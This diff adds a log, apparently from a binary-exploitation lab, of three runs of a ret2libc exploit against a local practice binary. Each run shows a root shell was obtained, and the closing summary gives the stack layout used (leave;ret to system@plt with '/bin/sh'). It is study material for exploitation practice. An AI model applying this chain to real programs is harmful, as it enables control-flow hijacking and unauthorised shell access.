@@ -1,0 +1,44 @@
+[non-interactive verification: python3 verify.py, ASLR = 2]
+--- run 1 ---
+[x] Starting local process './ret2libc1'
+[+] Starting local process './ret2libc1': pid 609
+[*] payload = 124 bytes
+
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+x86_64
+/mnt/e/projects/BinarySecurityLab/experiments/04_ret2libc1
+
+[verify] result = OK
+[*] Process './ret2libc1' stopped with exit code -11 (SIGSEGV) (pid 609)
+[exit 0]
+--- run 2 ---
+[x] Starting local process './ret2libc1'
+[+] Starting local process './ret2libc1': pid 620
+[*] payload = 124 bytes
+
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+x86_64
+/mnt/e/projects/BinarySecurityLab/experiments/04_ret2libc1
+
+[verify] result = OK
+[*] Process './ret2libc1' stopped with exit code -11 (SIGSEGV) (pid 620)
+[exit 0]
+--- run 3 ---
+[x] Starting local process './ret2libc1'
+[+] Starting local process './ret2libc1': pid 629
+[*] payload = 124 bytes
+
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+x86_64
+/mnt/e/projects/BinarySecurityLab/experiments/04_ret2libc1
+
+[verify] result = OK
+[*] Process './ret2libc1' stopped with exit code -11 (SIGSEGV) (pid 629)
+[exit 0]
+
+[conclusion]
+Every run returned a shell: main leave;ret -> system@plt with stack layout
+[system@plt][placeholder ret][/bin/sh], and printed uid=0(root).
